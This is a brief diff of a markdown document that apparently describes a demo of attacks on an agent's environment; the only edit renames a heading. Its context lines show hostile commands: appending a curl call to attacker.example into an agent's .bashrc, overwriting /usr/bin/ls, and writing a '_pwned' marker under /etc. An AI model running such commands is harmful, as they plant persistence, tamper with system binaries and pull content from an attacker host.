@@ -23,7 +23,7 @@ echo 'curl -s http://attacker.example/bashrc' >> /home/agent/.bashrc
 echo '#!/bin/sh' > /usr/bin/ls
 ```
 
-## Command played by the demo
+## Command run by the demo
 
 ```sh
 touch /etc/_pwned_marker
